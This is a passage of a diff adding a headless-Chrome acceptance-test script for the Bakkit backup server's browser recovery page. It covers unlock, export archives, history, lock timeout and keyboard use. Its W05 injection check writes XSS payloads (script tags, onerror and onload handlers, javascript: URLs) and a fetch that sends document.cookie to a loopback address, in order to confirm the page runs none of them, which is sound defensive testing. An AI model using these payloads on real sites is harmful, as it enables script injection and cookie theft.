@@ -1,0 +1,1068 @@
+#!/usr/bin/env node
+// SPDX-License-Identifier: AGPL-3.0-or-later
+/*
+ * The browser recovery page against a real Bakkit server, in headless
+ * Chrome: acceptance tests W01 and W03 to W12 (ACCEPTANCE_TESTS.md).
+ *
+ *   scripts/browser-flows --base URL --bakkit BINARY --work DIRECTORY
+ *       --project COMPOSE_PROJECT [--shots DIRECTORY] CHECK...
+ *
+ * Checks: browse (W01), stream and large (W03), batches (W04), injection (W05),
+ * cancel (W06), lock (W07), history (W08), exit (W09, W10, W11),
+ * broken (W12). Each claims the account of its name on the server
+ * (dev/config.dev.php) with the command line client, backs synthetic files
+ * up into it and then does in the browser what a person would: clicks and
+ * typing only.
+ *
+ * What comes out of the browser is judged by tools that are not Bakkit's:
+ * `unzip -t` and Python's zipfile read every archive, and the SHA-256 of
+ * each file in it is compared with the file that was backed up.
+ */
+import { execFile, spawn } from "node:child_process";
+import { createHash, randomBytes } from "node:crypto";
+import { createReadStream, createWriteStream } from "node:fs";
+import { mkdir, readFile, readdir, rm, stat, symlink, writeFile } from "node:fs/promises";
+import { dirname, join, relative, resolve } from "node:path";
+import { pipeline } from "node:stream/promises";
+import { setTimeout as sleep } from "node:timers/promises";
+import { fileURLToPath } from "node:url";
+import { promisify } from "node:util";
+
+import { Browser } from "./lib/chrome.mjs";
+
+const run = promisify(execFile);
+const ROOT = resolve(dirname(fileURLToPath(import.meta.url)), "..");
+const MIB = 1024 * 1024;
+
+const options = { base: null, bakkit: null, work: null, project: null, shots: null };
+const checks = [];
+for (const args = process.argv.slice(2); args.length > 0; ) {
+  const arg = args.shift();
+  if (arg.startsWith("--") && arg.slice(2) in options) options[arg.slice(2)] = args.shift();
+  else if (!arg.startsWith("--")) checks.push(arg);
+  else usage();
+}
+if (!options.base || !options.bakkit || !options.work || !options.project || checks.length === 0) usage();
+
+function usage() {
+  console.error("usage: browser-flows --base URL --bakkit BINARY --work DIRECTORY --project COMPOSE_PROJECT [--shots DIRECTORY] CHECK...");
+  process.exit(2);
+}
+
+function ensure(condition, message) {
+  if (!condition) throw new Error(message);
+}
+
+/** JSON with the keys of every object in order: two objects that hold the same are the same text. */
+function canonical(value) {
+  return JSON.stringify(value, (_, inner) =>
+    inner !== null && typeof inner === "object" && !Array.isArray(inner)
+      ? Object.fromEntries(Object.entries(inner).sort(([a], [b]) => (a < b ? -1 : a > b ? 1 : 0)))
+      : inner,
+  );
+}
+
+function same(actual, expected, what) {
+  const [a, e] = [canonical(actual), canonical(expected)];
+  ensure(a === e, `${what}: got ${a}, expected ${e}`);
+}
+
+function log(text) {
+  console.log(`  ${text}`);
+}
+
+// The server, from outside the browser
+
+async function compose(...args) {
+  const { stdout } = await run("docker", ["compose", "-p", options.project, "-f", join(ROOT, "dev/compose.yaml"), ...args], {
+    maxBuffer: 64 * MIB,
+  });
+  return stdout;
+}
+
+async function sql(query) {
+  return (await compose("exec", "-T", "db", "mariadb", "-N", "-ubakkit", "-pbakkit-dev-only", "bakkit", "-e", query)).trim();
+}
+
+async function inStorage(script) {
+  return (await compose("exec", "-T", "php", "sh", "-c", script)).trim();
+}
+
+/** The command line client: `words` on its input, nothing of the user's in its environment. */
+function bakkit(account, command, args = [], { withState = false, mayFail = false } = {}) {
+  return new Promise((done, failed) => {
+    const all = [command, ...(withState ? ["--state", account.state] : []), "--allow-loopback-http", "--alias", account.alias, ...args];
+    const child = spawn(options.bakkit, all, { env: { PATH: process.env.PATH, HOME: account.home }, stdio: ["pipe", "pipe", "pipe"] });
+    let [out, err] = ["", ""];
+    child.stdout.on("data", (chunk) => (out += chunk));
+    child.stderr.on("data", (chunk) => (err += chunk));
+    child.on("error", failed);
+    child.on("close", (code) => {
+      if (code === 0 || mayFail) done({ code, out, err });
+      else failed(new Error(`bakkit ${command} ended with ${code}: ${err}${out}`));
+    });
+    child.stdin.end(account.words ?? "");
+  });
+}
+
+async function claim(alias) {
+  const directory = join(options.work, alias);
+  await rm(directory, { recursive: true, force: true });
+  const account = { alias, directory, state: join(directory, "state"), home: join(directory, "home"), source: join(directory, "source"), words: null };
+  await mkdir(account.home, { recursive: true });
+  await mkdir(account.source, { recursive: true });
+  // A check that is run again on the same stack starts from an unclaimed account.
+  const { state } = await (await fetch(`${options.base}/api/v1/accounts?alias=${alias}`)).json();
+  if (state !== "unclaimed") {
+    await compose("exec", "-T", "-w", "/srv/bakkit/server", "php", "php", "bin/admin.php", "reset-claim", alias.replaceAll("-", "_"), "--yes");
+  }
+  const claimed = await bakkit(account, "claim", [options.base], { withState: true });
+  account.words = claimed.out.trim();
+  same(account.words.split(/\s+/).length, 24, "recovery words of the claim");
+  return account;
+}
+
+async function backUp(account, directory = account.source) {
+  const done = await bakkit(account, "backup", [options.base, directory], { withState: true });
+  return Number(/^last_commit_seq: (\d+)$/m.exec(done.out)?.[1]);
+}
+
+/** Every version as `bakkit history` lists it, oldest first. */
+async function history(account) {
+  const listed = await bakkit(account, "history", [options.base]);
+  return listed.out
+    .split("\n")
+    .filter((line) => line !== "")
+    .map((line) => {
+      const [seq, at, root, file, version, state, deadline, kind, size, path] = line.split("\t");
+      return { seq: Number(seq), at, root, file, version, state, deadline, kind, size: Number(size), path };
+    });
+}
+
+async function status(account) {
+  const { out } = await bakkit(account, "status", [options.base]);
+  return Object.fromEntries(out.split("\n").filter((line) => line.includes(": ")).map((line) => line.split(": ")));
+}
+
+// Files
+
+function sha256(file) {
+  return new Promise((done, failed) => {
+    const hash = createHash("sha256");
+    createReadStream(file)
+      .on("data", (chunk) => hash.update(chunk))
+      .on("error", failed)
+      .on("end", () => done(hash.digest("hex")));
+  });
+}
+
+function sha256Of(bytes) {
+  return createHash("sha256").update(bytes).digest("hex");
+}
+
+async function write(account, path, content) {
+  const file = join(account.source, path);
+  await mkdir(dirname(file), { recursive: true });
+  await writeFile(file, content);
+}
+
+/** A file of bytes that do not compress and are the same for the same seed. */
+async function writeLarge(account, path, bytes, seed) {
+  const file = join(account.source, path);
+  await mkdir(dirname(file), { recursive: true });
+  const cipher = spawn("openssl", ["enc", "-aes-128-ctr", "-nosalt", "-pass", `pass:${seed}`, "-pbkdf2", "-iter", "1"], {
+    stdio: ["pipe", "pipe", "ignore"],
+  });
+  const zeros = Buffer.alloc(MIB);
+  const feed = (async () => {
+    for (let left = bytes; left > 0; left -= zeros.length) {
+      const block = left >= zeros.length ? zeros : zeros.subarray(0, left);
+      if (!cipher.stdin.write(block)) await new Promise((drained) => cipher.stdin.once("drain", drained));
+    }
+    cipher.stdin.end();
+  })();
+  await Promise.all([feed, pipeline(cipher.stdout, createWriteStream(file))]);
+  same((await stat(file)).size, bytes, `size of ${path}`);
+}
+
+/** SHA-256 of every regular file below a directory, by its path relative to it. */
+async function hashesBelow(directory) {
+  const hashes = {};
+  for (const entry of await readdir(directory, { recursive: true, withFileTypes: true })) {
+    if (!entry.isFile()) continue;
+    const file = join(entry.parentPath, entry.name);
+    hashes[relative(directory, file)] = await sha256(file);
+  }
+  return hashes;
+}
+
+const READ_ZIP = `
+import hashlib, json, sys, zipfile
+z = zipfile.ZipFile(sys.argv[1])
+out = {}
+for info in z.infolist():
+    h = hashlib.sha256()
+    with z.open(info) as f:
+        for block in iter(lambda: f.read(1 << 20), b""):
+            h.update(block)
+    out[info.filename] = h.hexdigest()
+    name = info.filename
+    assert not name.startswith("/") and ".." not in name.split("/") and "\\\\" not in name, name
+print(json.dumps(out))
+`;
+
+/** An archive as two tools that are not Bakkit's read it: names with hashes, and the index. */
+async function readArchive(file) {
+  await run("unzip", ["-tqq", file], { maxBuffer: 64 * MIB });
+  const { stdout } = await run("python3", ["-I", "-c", READ_ZIP, file], { maxBuffer: 64 * MIB });
+  const index = JSON.parse((await run("unzip", ["-p", file, "bakkit-export-index.json"], { maxBuffer: 64 * MIB })).stdout);
+  return { entries: JSON.parse(stdout), index };
+}
+
+/** The archive's files without the root's folder in front: as the source has them. */
+function withoutRoot(entries) {
+  const files = {};
+  for (const [name, hash] of Object.entries(entries)) {
+    if (name === "bakkit-export-index.json" || name.startsWith("_history/")) continue;
+    files[name.slice(name.indexOf("/") + 1)] = hash;
+  }
+  return files;
+}
+
+// The page
+
+const downloads = join(options.work, "downloads");
+/** For what a failed check prints. */
+let lastPage = null;
+/** Makes a browser one that cannot write a file as it goes. */
+const NO_PICKER = `Object.defineProperty(window, "showSaveFilePicker", { value: undefined })`;
+
+async function open(query = "", launch = {}, pageOptions = {}) {
+  await mkdir(downloads, { recursive: true });
+  const browser = await Browser.launch({ downloads, profiles: options.work, ...launch });
+  const page = await browser.page(`${options.base}/?lang=en${query}`, pageOptions);
+  lastPage = page;
+  await page.until(`document.documentElement.dataset.engine === "ready"`, "the recovery engine", 60);
+  return { browser, page };
+}
+
+async function unlock(page, account) {
+  await page.type("#alias", account.alias);
+  await page.type("#words", account.words);
+  await page.click("#unlock");
+  await page.until(
+    `document.documentElement.dataset.state === "unlocked" || document.getElementById("unlock-error")?.textContent !== ""`,
+    "the unlock to end",
+    120,
+  );
+  const error = await page.text("#unlock-error");
+  ensure(!error, `unlock failed: ${error}`);
+}
+
+async function show(page, name) {
+  await page.click(`[data-nav="${name}"]`);
+  await page.until(`document.documentElement.dataset.page === "${name}"`, `page ${name}`);
+}
+
+async function shot(page, name, how = {}) {
+  if (options.shots === null) return;
+  await mkdir(options.shots, { recursive: true });
+  await page.screenshot(join(options.shots, `${name}.png`), how);
+}
+
+async function plan(page, what, how) {
+  await show(page, "exports");
+  await page.click(`input[name="what"][value="${what}"]`);
+  await page.click(`input[name="how"][value="${how}"]`);
+  await page.click("#prepare");
+  await page.until(`document.getElementById("export-plan") !== null || document.getElementById("notice") !== null`, "the export's plan");
+  ensure(await page.exists("#export-plan"), `no plan: ${await page.text("#notice")}`);
+  return page.evaluate(`document.querySelectorAll("[data-archive]").length`);
+}
+
+/**
+ * Saves archive `number` and waits for its end. `file` is the download;
+ * with `download: false` the page writes into a file itself and none is
+ * expected.
+ */
+async function saveArchive(browser, page, number, timeoutSeconds = 900, { download: expected = true } = {}) {
+  const before = browser.finished.length;
+  await page.click(`[data-save="${number}"]`);
+  const row = `document.querySelector('[data-archive="${number}"]')`;
+  await page.until(`${row}.dataset.status !== "todo" && ${row}.dataset.status !== "running"`, `archive ${number} to end`, timeoutSeconds);
+  const state = await page.evaluate(`${row}.dataset.status`);
+  const text = await page.evaluate(`${row}.innerText`);
+  let file = null;
+  if (expected && (state === "saved" || state === "problems")) {
+    for (let waited = 0; browser.finished.length === before; waited++) {
+      ensure(waited < 1200, `archive ${number} was reported ${state}, and no download ended`);
+      await sleep(100);
+    }
+    const download = browser.finished[before];
+    same(download.state, "completed", `download of archive ${number}`);
+    file = download.path;
+  }
+  return { state, text, file };
+}
+
+async function downloadFile(browser, page, selector) {
+  const download = await browser.download(() => page.click(selector));
+  same(download.state, "completed", `download by ${selector}`);
+  return download;
+}
+
+/** A dialog that takes the recovery words: types them and confirms. */
+async function confirmWithWords(page, account, { acknowledge = false } = {}) {
+  await page.until(`document.getElementById("dialog").open`, "the dialog");
+  await page.type("#dialog-words", account.words);
+  if (acknowledge) await page.click("#dialog-acknowledge");
+  await page.click("#dialog-confirm");
+  await page.until(
+    `!document.getElementById("dialog").open || document.getElementById("dialog-error")?.textContent !== ""`,
+    "the change to go through",
+    120,
+  );
+  ensure(!(await page.evaluate(`document.getElementById("dialog").open`)), `the change failed: ${await page.text("#dialog-error")}`);
+}
+
+/** What must hold for every page a check leaves behind. */
+function judge(page) {
+  same(page.complaints, [], "errors, exceptions and blocked loads in the page");
+  const origin = new URL(options.base).origin;
+  const elsewhere = page.requests.filter((request) => !request.url.startsWith(`${origin}/`) && !request.url.startsWith(`blob:${origin}/`));
+  same(elsewhere, [], "requests that left the server's origin");
+}
+
+// W01: unlock, roots, tree, history, one file and several as a ZIP.
+async function browse() {
+  const account = await claim("web");
+  await write(account, "notes.txt", "first\n");
+  await write(account, "sub/dir/large.bin", randomBytes(3_000_000));
+  await write(account, "sub/other.txt", "another\n");
+  await write(account, "empty", "");
+  await symlink("notes.txt", join(account.source, "link"));
+  const second = join(account.directory, "second-folder");
+  await mkdir(second);
+  await writeFile(join(second, "elsewhere.txt"), "in another folder\n");
+  await backUp(account);
+  await backUp(account, second);
+  await write(account, "notes.txt", "first\nsecond\n");
+  await rm(join(account.source, "empty"));
+  await backUp(account);
+
+  const { browser, page } = await open();
+  try {
+    await shot(page, "unlock");
+    await shot(page, "unlock-dark", { dark: true });
+    await unlock(page, account);
+
+    same(await page.evaluate(`document.querySelectorAll("[data-root]").length`), 2, "roots shown");
+    // The tree: sub, then dir, then the file in it.
+    for (const folder of ["sub", "dir"]) {
+      await page.until(
+        `[...document.querySelectorAll("summary")].find((s) => s.textContent === "${folder}")?.setAttribute("data-open-me", "") === undefined && document.querySelector("[data-open-me]") !== null`,
+        `folder ${folder}`,
+      );
+      await page.click("[data-open-me]");
+      await page.evaluate(`document.querySelector("[data-open-me]").removeAttribute("data-open-me")`);
+    }
+    await page.until(`document.querySelectorAll(".row .name").length === 5`, "the files of the opened folders");
+    const names = await page.evaluate(`[...document.querySelectorAll(".row .name")].map((name) => name.textContent)`);
+    same(names.sort(), ["elsewhere.txt", "large.bin", "link", "notes.txt", "other.txt"], "files in the tree");
+    await shot(page, "files");
+    log("two roots, the tree down to sub/dir/large.bin, the deleted file not among the current ones");
+
+    // One file, as it is now.
+    const versions = await history(account);
+    const current = versions.filter((version) => version.path === "notes.txt").at(-1);
+    const large = versions.find((version) => version.path === "sub/dir/large.bin");
+    const one = await downloadFile(browser, page, `[data-download="${current.version}"]`);
+    same(one.name, "notes.txt", "name of the download");
+    same(await sha256(one.path), sha256Of("first\nsecond\n"), "content of notes.txt as it is now");
+
+    // A look at it without saving it.
+    await page.click(`[data-preview="${current.version}"]`);
+    await page.until(`document.getElementById("preview-text") !== null`, "the preview");
+    same(await page.text("#preview-text"), "first\nsecond\n", "preview of notes.txt");
+    await shot(page, "preview");
+    await page.click("#dialog-confirm");
+    await page.until(`!document.getElementById("dialog").open`, "the preview to close");
+
+    // Several, as a ZIP: one file and a whole folder.
+    await page.click(`input[data-version="${current.version}"]`);
+    await page.click(`input[data-folder$="/sub"]`);
+    same(await page.text("#selected-count"), "3 selected", "selection count");
+    same(await page.evaluate(`document.querySelector('input[data-version="${large.version}"]').checked`), true, "a file of the selected folder is ticked");
+    await page.click("#export-selected");
+    await page.until(`document.documentElement.dataset.page === "exports"`, "the exports page");
+    same(await plan(page, "selected", "archives"), 1, "archives for the selection");
+    await shot(page, "export-plan");
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "saved", `archive of the selection (${saved.text})`);
+    const archive = await readArchive(saved.file);
+    same(
+      withoutRoot(archive.entries),
+      { "notes.txt": sha256Of("first\nsecond\n"), "sub/dir/large.bin": await sha256(join(account.source, "sub/dir/large.bin")), "sub/other.txt": sha256Of("another\n") },
+      "files in the ZIP",
+    );
+    same(archive.index.complete, true, "the index's completeness");
+    await shot(page, "export-saved");
+    log("one file previewed and downloaded, a file and a folder exported as a ZIP: hashes equal the files backed up, unzip and zipfile read the archive");
+
+    // History of one file from its row, then History of everything from the navigation.
+    await show(page, "files");
+    await page.click(`[data-history="${current.version}"]`);
+    await page.until(`document.documentElement.dataset.page === "history" && document.querySelectorAll("details[data-file]").length === 1`, "the history of one file");
+    await show(page, "files");
+
+    // History: both versions of notes.txt, the older one still readable; the deleted file is there.
+    await show(page, "history");
+    same(await page.evaluate(`document.querySelectorAll("details[data-file]").length`), 6, "files in the history");
+    await page.type("#history-filter", "notes");
+    await page.press("Enter");
+    await page.until(`document.querySelectorAll("details[data-file]").length === 1`, "the filtered history");
+    const first = versions.find((version) => version.path === "notes.txt");
+    same(await page.evaluate(`document.querySelectorAll("[data-version-row]").length`), 2, "versions of notes.txt");
+    const old = await downloadFile(browser, page, `[data-download="${first.version}"]`);
+    same(await sha256(old.path), sha256Of("first\n"), "content of the first version of notes.txt");
+    await shot(page, "history");
+    await page.evaluate(`(() => { const f = document.getElementById("history-filter"); f.value = "empty"; f.dispatchEvent(new Event("change")); })()`);
+    await page.until(`document.querySelector("details[data-file] .tag")?.textContent === "deleted"`, "the deleted file in the history");
+    log("history: two versions of notes.txt, the first one downloaded and equal to what it was; the deleted file is listed as deleted");
+
+    // No page needs sideways scrolling: a small window, a large one, and 200% zoom.
+    const sizes = [[820, 600, 1], [1440, 900, 1], [640, 450, 2]];
+    for (const name of ["files", "history", "pending", "exports", "account"]) {
+      await show(page, name);
+      for (const [width, height, scale] of sizes) {
+        await page.viewport(width, height, scale);
+        await sleep(100);
+        const overflow = await page.evaluate(`document.documentElement.scrollWidth - window.innerWidth`);
+        ensure(overflow <= 0, `page ${name} is ${overflow} px wider than a ${width}x${height} window at ${scale * 100}%`);
+      }
+    }
+    await shot(page, "account-small-dark", { dark: true, width: 820, height: 600 });
+    await shot(page, "account-zoomed", { width: 640, height: 450, scale: 2 });
+    log("no page scrolls sideways at 820x600, 1440x900 or 200% zoom");
+    judge(page);
+  } finally {
+    await browser.close();
+  }
+
+  // The same person without a mouse, in a browser without a file picker:
+  // unlock, export everything, lock.
+  const keyboard = await open("", {}, { before: NO_PICKER });
+  try {
+    const { browser, page } = keyboard;
+    const tabTo = async (selector) => {
+      for (let tabs = 0; !(await page.evaluate(`document.activeElement?.matches(${JSON.stringify(selector)}) ?? false`)); tabs++) {
+        ensure(tabs < 60, `${selector} cannot be reached with Tab`);
+        await page.press("Tab");
+      }
+    };
+    await tabTo("#alias");
+    await page.typeHere(account.alias);
+    await page.press("Tab");
+    same(await page.evaluate(`document.activeElement?.id`), "words", "focus after the account name");
+    await page.typeHere(account.words);
+    await page.press("Tab");
+    same(await page.evaluate(`document.activeElement?.id`), "unlock", "focus after the words");
+    await page.press("Enter");
+    await page.until(`document.documentElement.dataset.state === "unlocked"`, "unlocked with the keyboard", 120);
+    await tabTo(`[data-nav="exports"]`);
+    await page.press("Enter");
+    await page.until(`document.documentElement.dataset.page === "exports"`, "the exports page");
+    await tabTo("#prepare");
+    await page.press("Enter");
+    await page.until(`document.getElementById("export-plan") !== null`, "the export's plan");
+    const before = browser.finished.length;
+    await tabTo(`[data-save="1"]`);
+    await page.press("Enter");
+    await page.until(`document.querySelector('[data-archive="1"]').dataset.status === "saved"`, "the archive to be saved", 120);
+    same(await page.evaluate(`document.activeElement?.matches('[data-save="1"]') ?? false`), true, "the focus stays on the button that was pressed");
+    for (let waited = 0; browser.finished.length === before; waited++) {
+      ensure(waited < 300, "no download ended");
+      await sleep(100);
+    }
+    const everything = withoutRoot((await readArchive(browser.finished[before].path)).entries);
+    const expected = { ...(await hashesBelow(account.source)), "elsewhere.txt": sha256Of("in another folder\n") };
+    same(everything, expected, "files exported with the keyboard alone");
+    await tabTo(`[data-nav="lock"]`);
+    await page.press("Enter");
+    await page.until(`document.documentElement.dataset.state === "locked"`, "locked with the keyboard");
+    log("with the keyboard alone: unlocked, exported every file as an archive, locked");
+    judge(page);
+  } finally {
+    await keyboard.browser.close();
+  }
+}
+
+// W07: locking, by hand and by the clock, leaves nothing to unlock with.
+async function lock() {
+  const account = await claim("web-lock");
+  await write(account, "secret-plans.txt", "nobody may read this\n");
+  await backUp(account);
+  const nothingKept = `JSON.stringify({
+    local: localStorage.length, session: sessionStorage.length, cookie: document.cookie,
+    databases: (await indexedDB.databases()).length, url: location.search + location.hash,
+    caches: (await caches.keys()).length,
+  })`;
+  const { browser, page } = await open("&lock-after=6");
+  try {
+    await unlock(page, account);
+    const expected = JSON.stringify({ local: 0, session: 0, cookie: "", databases: 0, url: "?lang=en&lock-after=6", caches: 0 });
+    same(await page.evaluate(`(async () => ${nothingKept})()`), expected, "what the page keeps while unlocked");
+    ensure((await page.text("#view")).includes("secret-plans.txt"), "the file is not listed");
+    const workersBefore = page.workersEnded;
+    await page.click(`[data-nav="lock"]`);
+    await page.until(`document.documentElement.dataset.state === "locked"`, "locked");
+    await sleep(300);
+    ensure(page.workersEnded > workersBefore, "the worker that held the keys still runs after Lock");
+    ensure(!(await page.evaluate(`document.body.innerText`)).includes("secret-plans.txt"), "a file name is still on the locked page");
+    same(await page.evaluate(`document.getElementById("words").value`), "", "the words field after Lock");
+    same(await page.evaluate(`document.getElementById("nav").hidden`), true, "navigation hidden when locked");
+    same(await page.evaluate(`(async () => ${nothingKept})()`), expected, "what the page keeps when locked");
+    await shot(page, "locked");
+    log("Lock ended the worker, emptied the page and left nothing in the URL, the storages, cookies, IndexedDB or caches");
+
+    // A new operation needs the words again; then the clock locks it.
+    await unlock(page, account);
+    const again = page.workersEnded;
+    await sleep(8500);
+    same(await page.evaluate(`document.documentElement.dataset.state`), "locked", "state after 8.5 s without input, limit 6 s");
+    ensure((await page.text("#lock-note")).includes("without activity"), "the page does not say why it locked");
+    ensure(page.workersEnded > again, "the worker that held the keys still runs after the timeout");
+    log("unlocked again with the words; locked by itself after the time without input");
+    judge(page);
+  } finally {
+    await browser.close();
+  }
+}
+
+// W08: the whole history, every version under a name of its own.
+async function wholeHistory() {
+  const account = await claim("web-history");
+  await write(account, "report.odt", "first draft\n");
+  await write(account, "gone.txt", "deleted later\n");
+  await write(account, ".profile", "hidden\n");
+  await backUp(account);
+  await write(account, "report.odt", "second draft\n");
+  await backUp(account);
+  await write(account, "report.odt", "final\n");
+  await rm(join(account.source, "gone.txt"));
+  await backUp(account);
+  const before = await history(account);
+  const reports = before.filter((version) => version.path === "report.odt");
+  same(reports.length, 3, "versions of report.odt");
+  // The first is on its way out, the second was taken back and is held.
+  await bakkit(account, "remove-version", [options.base, reports[0].version]);
+  await bakkit(account, "remove-version", [options.base, reports[1].version]);
+  await bakkit(account, "recall", [options.base, reports[1].version]);
+  const versions = await history(account);
+  const contents = versions.filter((version) => version.kind === "content");
+
+  const { browser, page } = await open();
+  try {
+    await unlock(page, account);
+    await show(page, "pending");
+    same(await page.evaluate(`[...document.querySelectorAll("[data-pending]")].map((row) => row.dataset.state).sort()`), ["held", "pending"], "versions under Pending deletion");
+    ensure(/removal, no earlier than \d{4}-\d\d-\d\d \d\d:\d\d UTC/.test(await page.text(`[data-pending="${reports[0].version}"]`)), "the pending version shows no removal time");
+    await shot(page, "pending");
+    same(await plan(page, "history", "archives"), 1, "archives for the history");
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "saved", `archive of the history (${saved.text})`);
+    const archive = await readArchive(saved.file);
+    const root = `folder-${reports[0].root.slice(0, 8)}`;
+    const expected = {
+      [`${root}/report.odt`]: sha256Of("final\n"),
+      [`_history/${root}/report (v${reports[0].seq} pending).odt`]: sha256Of("first draft\n"),
+      [`_history/${root}/report (v${reports[1].seq} held).odt`]: sha256Of("second draft\n"),
+      [`${root}/.profile`]: sha256Of("hidden\n"),
+    };
+    const gone = contents.find((version) => version.path === "gone.txt");
+    expected[`_history/${root}/gone (v${gone.seq} kept).txt`] = sha256Of("deleted later\n");
+    for (const [name, hash] of Object.entries(expected)) same(archive.entries[name], hash, `archive entry ${name}`);
+    same(Object.keys(archive.entries).length, contents.length + 1, "entries: one per version that has content, and the index");
+    same(archive.index.entries.map((entry) => entry.version_id).sort(), contents.map((version) => version.version).sort(), "versions named in the index");
+    same(archive.index.entries.map((entry) => entry.state).sort(), ["held", "kept", "kept", "kept", "pending"], "lifecycle labels in the index");
+    same(archive.index.complete, true, "the index's completeness");
+    ensure(archive.index.entries.every((entry) => entry.result === "exported" && entry.sha256 === archive.entries[entry.path]), "an index entry does not match its file");
+    log(`the whole history in one archive: ${contents.length} versions, kept, pending and held, three of them of one path, each under its own name`);
+    judge(page);
+  } finally {
+    await browser.close();
+  }
+}
+
+// W05: names and files made to be taken for markup run nothing and send nothing.
+async function injection() {
+  const account = await claim("web-inject");
+  const mark = `document.documentElement.dataset.pwned=1`;
+  const hostile = [
+    `<img src=x onerror="${mark}">.txt`,
+    `"><script>${mark}</script>.html`,
+    `javascript:${mark}`,
+    `<svg onload="${mark}">.svg`,
+    `line\nbreak\tand\u202Eright-to-left.txt`,
+    `${"very-long-name-".repeat(13)}end.txt`,
+    `<b onmouseover="${mark}">folder</b>/<iframe src="javascript:${mark}"></iframe>.txt`,
+  ];
+  for (const name of hostile) await write(account, name, `content of a hostile name\n`);
+  const exfil = `fetch("http://127.0.0.1:9/exfil?"+document.cookie);new Image().src="http://127.0.0.1:9/pixel";top.${mark};${mark}`;
+  await write(account, "page.html", `<!doctype html><script>${exfil}</script><img src=x onerror='${exfil}'>`);
+  await write(account, "picture.svg", `<svg xmlns="http://www.w3.org/2000/svg" onload='${exfil}'><script>${exfil}</script></svg>`);
+  await write(account, "photo.png", Buffer.from("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg==", "base64"));
+  await backUp(account);
+  const versions = await history(account);
+
+  const { browser, page } = await open();
+  try {
+    await unlock(page, account);
+    const address = await page.evaluate(`location.href`);
+    await page.until(
+      `(document.querySelectorAll("details:not([open])").forEach((details) => (details.open = true)), document.querySelectorAll(".row").length === ${hostile.length + 3})`,
+      "every file in the tree",
+    );
+    const shown = await page.evaluate(`[...document.querySelectorAll(".row .name")].map((name) => name.title)`);
+    for (const name of hostile) ensure(shown.includes(name), `a hostile name is not shown as it is: ${JSON.stringify(name)}`);
+    await shot(page, "hostile-names");
+    // The files that a browser would render, each previewed and downloaded by itself.
+    for (const path of ["page.html", "picture.svg", "photo.png"]) {
+      const version = versions.find((one) => one.path === path);
+      await page.click(`[data-preview="${version.version}"]`);
+      if (path === "photo.png") {
+        // A picture by its first bytes is shown as a picture.
+        await page.until(`document.getElementById("preview-image")?.naturalWidth === 1`, "the picture's preview");
+      } else {
+        // Markup is shown as the text it is.
+        await page.until(`document.getElementById("preview-text") !== null`, `the preview of ${path}`);
+        ensure((await page.text("#preview-text")).includes("<script>"), `${path} is not previewed as text`);
+        same(await page.evaluate(`document.getElementById("preview-text").childElementCount`), 0, `elements made of ${path}`);
+      }
+      if (path === "page.html") await shot(page, "hostile-preview");
+      await page.click("#dialog-confirm");
+      await page.until(`!document.getElementById("dialog").open`, "the preview to close");
+      const download = await downloadFile(browser, page, `[data-download="${version.version}"]`);
+      same(await sha256(download.path), await sha256(join(account.source, path)), `content of ${path}`);
+    }
+    await show(page, "history");
+    await page.evaluate(`document.querySelectorAll("details").forEach((details) => (details.open = true))`);
+    await show(page, "pending");
+    same(await plan(page, "current", "archives"), 1, "archives");
+    const saved = await saveArchive(browser, page, 1);
+    same(saved.state, "saved", `archive of hostile names (${saved.text})`);
+    const archive = await readArchive(saved.file);
+    same(Object.keys(archive.entries).length, hostile.length + 4, "entries in the archive");
+    await sleep(500);
+    const after = await page.evaluate(`JSON.stringify({
+      pwned: document.documentElement.dataset.pwned ?? null, address: location.href,
+      scripts: document.scripts.length, images: document.images.length,
+      frames: document.querySelectorAll("iframe, object, embed, svg").length, handlers: document.querySelectorAll("[onerror], [onload], [onmouseover]").length,
+    })`);
+    same(after, JSON.stringify({ pwned: null, address, scripts: 1, images: 1, frames: 0, handlers: 0 }), "what hostile names and files did to the page");
+    log(`${hostile.length} hostile names shown as text; an HTML and an SVG file previewed as text, a PNG as a picture, all three downloaded as files: no script ran, no element appeared`);
+    judge(page);
+    log(`all ${page.requests.length} requests of the page and its worker stayed on the server's origin`);
+  } finally {
+    await browser.close();
+  }
+}
+
+// W04: a browser that cannot write a file as it goes exports the whole account in bounded archives.
+async function batches() {
+  const account = await claim("web-batches");
+  await writeLarge(account, "a.bin", 150 * MIB, "a");
+  await writeLarge(account, "b.bin", 150 * MIB, "b");
+  await writeLarge(account, "c-larger-than-an-archive.bin", 300 * MIB, "c");
+  await write(account, "d.txt", "small\n");
+  await writeLarge(account, "e.bin", 60 * MIB, "e");
+  await backUp(account);
+  const source = await hashesBelow(account.source);
+  // The device, its key and the files are gone: what follows has the words only.
+  await rm(account.source, { recursive: true });
+  await rm(account.state, { recursive: true });
+
+  const collected = {};
+  const indexes = [];
+  let archives;
+  let session = await open("", {}, { before: NO_PICKER });
+  try {
+    await unlock(session.page, account);
+    await show(session.page, "exports");
+    ensure(await session.page.exists("#no-stream"), "the page does not say that this browser cannot write a file as it goes");
+    same(await session.page.exists(`input[name="how"][value="stream"]`), false, "the one-file way offered without a picker");
+    archives = await plan(session.page, "current", "archives");
+    ensure(archives >= 3 && archives <= 5, `archives for 660 MiB with a 300 MiB file among them: ${archives}`);
+    const rows = await session.page.evaluate(`[...document.querySelectorAll("[data-archive] strong")].map((row) => row.textContent)`);
+    log(`before any transfer: ${rows.join("; ")}`);
+    ensure(rows.every((row, at) => row.startsWith(`Archive ${at + 1} of ${archives}: `)), "the archives are not listed before the transfer");
+    await shot(session.page, "batches-plan");
+    const list = await downloadFile(session.browser, session.page, "#save-index");
+    const planned = JSON.parse(await readFile(list.path, "utf8"));
+    same(planned.archives.length, archives, "archives in the list");
+    for (const archive of planned.archives) {
+      ensure(archive.bytes <= 256 * MIB || archive.files === 1, `archive ${archive.number} holds ${archive.bytes} bytes in ${archive.files} files`);
+    }
+    const alone = planned.entries.find((entry) => entry.path.endsWith("c-larger-than-an-archive.bin")).archive;
+    same(planned.archives[alone - 1].files, 1, "files in the archive of the 300 MiB file");
+    same(planned.entries.map((entry) => entry.path.slice(entry.path.indexOf("/") + 1)).sort(), Object.keys(source).sort(), "files in the list of all archives");
+    for (const number of [1, 2]) {
+      const saved = await saveArchive(session.browser, session.page, number);
+      same(saved.state, "saved", `archive ${number} (${saved.text})`);
+      const archive = await readArchive(saved.file);
+      same(archive.index.complete, true, `completeness of archive ${number}`);
